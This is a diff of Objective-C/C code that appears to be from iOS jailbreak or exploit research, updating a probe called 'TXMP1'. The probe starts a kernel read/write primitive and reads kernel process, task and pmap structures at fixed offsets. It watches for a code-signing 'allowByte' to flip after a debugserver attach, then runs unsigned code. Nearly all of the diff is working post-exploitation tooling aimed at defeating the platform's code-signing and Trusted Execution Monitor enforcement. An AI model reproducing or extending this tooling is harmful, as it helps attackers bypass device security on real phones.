@@ -530,7 +530,13 @@ static void P1rPostExecAll(uint64_t mapAddr) {
 }
 
 
-extern BOOL krw_duo_springboard_ptrace_helper(int targetPid, const char* exePath, const char* outPath, krw_log_block_t logger, NSError** error);
+static void P1z9LogState(const char* tag, uint64_t txmAS, uint64_t procRO, uint64_t selfProc) {
+    uint8_t ab = 0xee; TXMP1Read(txmAS + 0x30, &ab, 1);
+    uint32_t csf = 0; TXMP1Read(procRO + 0x24, &csf, 4);
+    uint32_t lflag = 0; TXMP1Read(selfProc + 0x448, &lflag, 4);
+    uint32_t lflag2 = 0; TXMP1Read(selfProc + 0xdf0, &lflag2, 4);
+    TXMP1_LOG(@"P1Z9 STATE [%s] allowByte=%u csflags=%#x lflag448=%#x lflagdf0=%#x", tag, ab, csf, lflag, lflag2);
+}
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
@@ -538,9 +544,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z8.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z9.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z8 (SpringBoard debugserver access + harmless --help posix_spawn; zero KRW writes)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z9 (PC debugserver vAttach -> cs_allow_invalid -> PT_DETACH resume -> unsigned tests)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -557,7 +563,7 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       }
       KRWInfo info = krw_info();
       TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", info.kernelSlide, info.kernelBase);
-      sleep(2);
+      sleep(1);
       gKmapMin = 0xffffff8000000000ULL;
       gKmapMax = 0xffffffff00000000ULL;
 
@@ -568,32 +574,51 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           finish(NO);
           return;
       }
-      uint64_t sbProc = 0;
-      if (RCDemoResolveProcByPID(37, &sbProc) && sbProc) {
-          uint64_t sbProcRO = RCDemoPointerForAccess(TXMP1Read64(sbProc + 0x18));
-          uint32_t sbCsf = 0; TXMP1Read(sbProcRO + 0x24, &sbCsf, 4);
-          TXMP1_LOG(@"P1Z8 SpringBoard csflags=%#x (proc=%#llx)", sbCsf, (unsigned long long)sbProc);
-      }
-      uint64_t selfProc = 0;
+      uint64_t selfProc = 0, selfTask = 0, firstThread = 0, firstTro = 0; uint32_t firstCtid = 0;
       RCDemoResolveProcByPID(getpid(), &selfProc);
-      uint64_t selfProcRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
-      uint32_t csf0 = 0; TXMP1Read(selfProcRO + 0x24, &csf0, 4);
-      TXMP1_LOG(@"P1Z8 Terminus csflags before=%#x", csf0);
+      RCDemoResolveTaskForProc(selfProc, &selfTask, &firstThread, &firstTro, &firstCtid);
+      uint64_t map = RCDemoPointerForAccess(TXMP1Read64(selfTask + 0x28));
+      uint64_t pmap = RCDemoPointerForAccess(TXMP1Read64(map + 0x58));
+      uint64_t txmAS = RCDemoPointerForAccess(TXMP1Read64(pmap + 0x88));
+      uint64_t procRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
+      P1z9LogState("baseline", txmAS, procRO, selfProc);
+      TXMP1_LOG(@"P1Z9 READY pid=%d txmAS=%#llx", getpid(), (unsigned long long)txmAS);
 
-      NSString* exePath = NSBundle.mainBundle.executablePath;
-      NSError* rcErr = nil;
-      BOOL rcOk = krw_duo_springboard_ptrace_helper(getpid(), [exePath UTF8String], [docsDir UTF8String], ^(NSString* line) { TXMP1_LOG(@"RC: %@", line); }, &rcErr);
-      TXMP1_LOG(@"P1Z8 RC returned ok=%d err=%@ quarantined=%d", rcOk, rcErr.localizedDescription, krw_duo_worker_io_quarantined());
+      CFAbsoluteTime t0 = CFAbsoluteTimeGetCurrent();
+      CFAbsoluteTime firstAllowSeen = 0;
+      uint8_t prevAb = 0; uint32_t prevLflag = 0;
+      BOOL ranTests = NO;
+      int polls = 0;
+      while (CFAbsoluteTimeGetCurrent() - t0 < 150.0) {
+          uint8_t ab = 0; TXMP1Read(txmAS + 0x30, &ab, 1);
+          uint32_t lflag = 0; TXMP1Read(selfProc + 0x448, &lflag, 4);
+          polls++;
+          if (ab != prevAb || lflag != prevLflag || polls % 30 == 0) {
+              P1z9LogState(ab != prevAb ? "allow-change" : "poll", txmAS, procRO, selfProc);
+              prevAb = ab; prevLflag = lflag;
+          }
+          if (ab == 1 && firstAllowSeen == 0) {
+              firstAllowSeen = CFAbsoluteTimeGetCurrent();
+              TXMP1_LOG(@"P1Z9 allowByte==1 FIRST SEEN! Will run unsigned tests after 8s settle/resume window");
+          }
+          if (ab == 1 && firstAllowSeen != 0 && (CFAbsoluteTimeGetCurrent() - firstAllowSeen) >= 8.0) {
+              TXMP1_LOG(@"P1Z9 running POSTEXEC unsigned code tests now (allowByte=1 persisted %.1fs)", CFAbsoluteTimeGetCurrent() - firstAllowSeen);
+              P1rPostExecAll(map);
+              ranTests = YES;
+              P1z9LogState("after-postexec", txmAS, procRO, selfProc);
+              break;
+          }
+          usleep(100000);
+      }
 
-      uint32_t csf1 = 0; TXMP1Read(selfProcRO + 0x24, &csf1, 4);
-      TXMP1_LOG(@"P1Z8 Terminus csflags after=%#x", csf1);
-
+      uint8_t abEnd = 0; TXMP1Read(txmAS + 0x30, &abEnd, 1);
+      TXMP1_LOG(@"P1Z9 loop finished ranTests=%d final allowByte=%u elapsed=%.1fs", ranTests, abEnd, CFAbsoluteTimeGetCurrent() - t0);
       if (krw_duo_worker_io_quarantined()) {
-          TXMP1_LOG(@"RemoteCall quarantined; parking forever without deinit/exit");
+          TXMP1_LOG(@"RemoteCall quarantined; parking forever");
           for (;;) sleep(3600);
       }
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z8 PASS", ds);
-      finish(ds == KRWStatusOK);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z9 allowByte=%u ranTests=%d", ds, abEnd, ranTests);
+      finish(ds == KRWStatusOK && ranTests);
     });
 }
